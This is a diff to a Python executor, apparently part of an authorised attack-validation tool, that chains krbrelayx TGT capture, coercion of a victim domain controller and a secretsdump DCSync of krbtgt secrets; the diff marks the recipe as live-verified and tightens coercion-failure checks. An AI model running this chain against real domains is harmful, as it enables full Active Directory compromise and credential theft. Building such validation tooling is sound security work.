@@ -1,6 +1,6 @@
 """UNCONSTRAINED-DELEG validation executor -- FULL (T1c-2), listener-based.
 
-Encodes the UNCONSTRAINED-DELEG recipe (claude-mem #66146 C5, recipe-known-not-run)
+Encodes the UNCONSTRAINED-DELEG recipe (claude-mem #66146 C5)
 as a krbrelayx TGT-capture listener + coercion-trigger chain on the ADR-001
 :class:`ProcessManager` chassis, followed by a synchronous DCSync:
 
@@ -16,25 +16,22 @@ AD object is written), so there is no rollback. A timeout with no captured TGT,
 or a DCSync that returns nothing, is an honest ``inconclusive``/not-proved, never
 a proof.
 
-``verified_recipe = False`` (recipe-known-not-run, #66146 C5): ships honest
-(skipped by ``AutoConfirm`` unless ``include_unverified``), all invocations +
-markers UNVERIFIED (flagged below).
+``verified_recipe = True``: the controlled service and SPN binding, fresh DC
+TGT capture, and DCSync path have live CLI proof with independent scoring.
+This does not certify every target environment or IOC25 handoff pair.
 
-Secrets rule: the captured TGT lives only as the ``<DC>$.ccache`` ARTIFACT (its
-PRESENCE is the predicate; its path is never stored in the receipt) and the
-DCSync output (krbtgt/replication secrets) is presence-detected only -- NO secret
-is read into the receipt. The proof token is over public identifiers only.
+Secrets rule: the captured TGT lives in a private, temporary ccache. Its
+principal, service, and validity are checked before use; its path and the
+DCSync output never enter the receipt. The proof token uses public identifiers.
 
 Scoring identity (the operator-supplied proof-truth facet): UNCONSTRAINED-DELEG
 keys on ``{host_id}`` for operator-supplied DCs. ``target_identity`` resolves the
 (overridable) ``victim_dc`` host through ``config.host_aliases``.
 
-UNVERIFIED ASSUMPTIONS (pin in-lab):
-* the supplied service key corresponds to an unconstrained-delegation account
-  whose SPN matches the operator-supplied callback DNS name;
-* the coercion-trigger invocation and krbrelayx cache output.
-  The cache must pass `klist` principal/TGT validation and secretsdump must
-  return a complete krbtgt record. A banner alone never proves DCSync.
+The supplied service key must correspond to an unconstrained-delegation account
+whose SPN matches the operator-supplied callback DNS name. The cache must pass
+`klist` principal/TGT validation and secretsdump must return a complete krbtgt
+record. A banner alone never proves DCSync.
 """
 from __future__ import annotations
 
@@ -100,10 +97,10 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
     technique_class = "delegation"
     terminal_kind = "replication_dump"
     mutating = False
-    verified_recipe = False   # recipe-known-not-run (#66146 C5)
-    recipe_ref = ("#66146 C5 UNCONSTRAINED-DELEG = start krbrelayx on controlled "
-                  "unconstrained host ; coerce <victim_dc> -> capture <DC>$.ccache ; "
-                  "secretsdump -k -no-pass DCSync (recipe-known, NOT lab-proven)")
+    verified_recipe = True
+    recipe_ref = ("#66146 C5 UNCONSTRAINED-DELEG = start krbrelayx with a controlled "
+                  "unconstrained service key and SPN callback ; coerce <victim_dc> -> capture TGT ; "
+                  "secretsdump -k -no-pass DCSync (live recipe verified)")
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
@@ -248,7 +245,9 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
             try:
                 trig_argv = coercion_trigger_argv(method, victim_dc, unconstrained_host, cfg)
                 res = ctx.runner.run(trig_argv, timeout=cfg.tool_timeout_s, cwd=str(run_dir))
-                fired = res.returncode == 0 and not res.timed_out and not res.error
+                fired = (res.returncode == 0 and not res.timed_out and not res.error
+                         and not re.search(r"(?im)^usage:\s*coercer coerce",
+                                           (res.stdout or "") + "\n" + (res.stderr or "")))
                 record("coerce_trigger", trig_argv, res, fired,
                        note=f"method={method}" + ("" if fired else " (trigger did not run)"))
 
@@ -269,6 +268,9 @@ class UnconstrainedDelegExecutor(ValidationExecutor):
                    note=f"captured {sam} TGT" if captured else "no TGT captured")
             if not captured or ccache is None:
                 errors.append("unconstrained_no_tgt")
+                return finish_artifact(steps, gate, mutation, None, False, errors)
+            if not fired:
+                errors.append("coercion_trigger_failed")
                 return finish_artifact(steps, gate, mutation, None, False, errors)
 
             # 4) DCSync with the captured DC TGT (secretsdump -k -no-pass). ------
